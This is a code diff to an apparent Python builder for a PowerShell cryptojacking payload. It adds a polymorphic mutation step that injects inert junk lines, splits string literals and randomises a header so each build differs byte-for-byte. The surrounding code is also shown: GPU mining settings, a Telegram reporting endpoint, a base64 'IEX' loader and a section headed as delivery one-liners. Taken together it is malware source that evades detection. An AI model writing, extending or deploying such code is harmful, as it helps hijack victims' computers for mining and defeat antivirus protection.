@@ -29,7 +29,7 @@ def build_cfg(a):
         'gpuMode': a.gpu_mode, 'gpuThreads': a.gpu_threads, 'gpuIntensity': a.gpu_intensity,
         'gpuWorksize': a.gpu_worksize, 'cudaBlocks': a.cuda_blocks,
         'cpuDisabled': bool(a.cpu_disabled), 'gpuCuda': bool(a.cuda_plugin),
-        'updateUrl': a.update_url or '', 'updateEvery': a.update_every, 'stallRestarts': a.stall_restarts, 'autoTune': not a.no_auto_tune, 'tgApi': a.tg_api or 'https://api.telegram.org',
+        'updateUrl': a.update_url or '', 'updateEvery': a.update_every, 'stallRestarts': a.stall_restarts, 'autoTune': not a.no_auto_tune, 'poly': not a.no_poly, 'tgApi': a.tg_api or 'https://api.telegram.org',
     }
     if a.hours:
         lo, hi = a.hours.split('-'); cfg['activeFrom'], cfg['activeTo'] = int(lo), int(hi)
@@ -37,10 +37,12 @@ def build_cfg(a):
         cfg['activeFrom'], cfg['activeTo'] = -1, -1
     return cfg
 
-def render(cfg):
+def render(cfg, seed=None):
     tpl = open(TPL, encoding='utf-8').read()
     poly = tpl.replace('__CFG_B64__', b64(json.dumps(cfg, separators=(',', ':'))))
     poly = poly.replace('__SELF_B64__', b64(poly.replace('__SELF_B64__', '')))
+    if cfg.get('poly', True):
+        poly = polymorph(poly, seed)
     return poly
 
 def loader(poly):
@@ -52,6 +54,90 @@ def loader(poly):
             "\n$s=[Text.Encoding]::UTF8.GetString([Convert]::FromBase64String($b))\n"
             "$env:CJ_MODE=$env:CJ_MODE\n"
             "IEX $s\n")
+
+
+# ---------------------------------------------------------------- polymorph --
+import hashlib as _hl
+
+_VOW = "aeiou"
+_CONS = "bcdfghjklmnpqrstvwxyz"
+
+
+def _rand_ident(rng, n=10):
+    return rng.choice(_CONS) + "".join(rng.choice(_CONS + _VOW) for _ in range(n - 1))
+
+
+def _junk_lines(rng, count):
+    """Semantically inert PowerShell: assignments never read, ops with no side effect."""
+    out = []
+    for _ in range(count):
+        a, b = _rand_ident(rng), _rand_ident(rng)
+        kind = rng.randint(0, 3)
+        if kind == 0:
+            out.append("$%s = %d" % (a, rng.randint(1, 99999)))
+        elif kind == 1:
+            out.append("$%s = $%s + %d" % (a, b, rng.randint(0, 99)))
+        elif kind == 2:
+            out.append("$%s = \"\"" % a)   # empty string, never used
+        else:
+            out.append("$%s = @()" % a)
+    return out
+
+
+def _split_strings(text, rng):
+    """Split a long single-quoted literal into a concatenation.
+
+    Very conservative on purpose: only lines containing EXACTLY two single
+    quotes are touched, so we can never cut through a hash-literal expression
+    like  'enabled' = $false  (splitting that yields  $fa' + 'lse  -> parse error).
+    """
+    out = []
+    for line in text.split("\n"):
+        stripped = line.lstrip()
+        if (len(line) > 120 and line.count("'") == 2
+                and not stripped.startswith("#") and rng.random() < 0.30):
+            a, z = line.index("'"), line.rindex("'")
+            lit = line[a + 1:z]
+            if len(lit) > 60:
+                mid = len(lit) // 2
+                out.append(line[:a] + "'" + lit[:mid] + "' + '" + lit[mid:] + "'" + line[z + 1:])
+                continue
+        out.append(line)
+    return "\n".join(out)
+
+
+def polymorph(poly_src, seed=None):
+    """Return a functionally identical but byte-different payload.
+
+    - randomises the header comment block
+    - injects inert junk assignments at random points
+    - splits a few long literals into concatenations
+    """
+    rng = random.Random(seed)
+    lines = poly_src.split("\n")
+
+    # 1. junk injection (before the entry switch so nothing depends on it)
+    anchor = None
+    for i, ln in enumerate(lines):
+        if ln.startswith("switch ($Mode)"):
+            anchor = i
+            break
+    if anchor is not None:
+        junk = _junk_lines(rng, rng.randint(6, 14))
+        lines = lines[:anchor] + junk + lines[anchor:]
+
+    body = "\n".join(lines)
+
+    # 2. literal splitting
+    body = _split_strings(body, rng)
+
+    # 3. randomised banner
+    tag = _rand_ident(rng, 6)
+    banner = ("# {0} :: build {1} :: {2}\n"
+              "# {3}\n").format(tag, _hl.sha256(body.encode()).hexdigest()[:12],
+                                 rng.randint(100000, 999999), _rand_ident(rng, 12).upper())
+    return banner + body
+
 
 CMDS = r"""==========================================================================
  CRYPTOJACK - DELIVERY ONE-LINERS    (replace HOST)
@@ -141,11 +227,13 @@ def main():
     ap.add_argument('--emit-exe', action='store_true', help='also compile a single .exe launcher')
     ap.add_argument('--stall-restarts', type=int, default=3)
     ap.add_argument('--tg-api', default=None, help='override Telegram API base (proxy/testing)')
+    ap.add_argument('--no-poly', action='store_true', help='disable polymorphic mutation')
+    ap.add_argument('--seed', type=int, default=None, help='deterministic poly seed')
     ap.add_argument('--no-auto-tune', action='store_true', help='disable VRAM-based GPU auto-tune')
     a = ap.parse_args()
 
     cfg  = build_cfg(a)
-    poly = render(cfg)
+    poly = render(cfg, a.seed)
     os.makedirs(OUT, exist_ok=True)
 
     w = lambda n, d: open(os.path.join(OUT, n), 'w', encoding='utf-8', newline='').write(d)
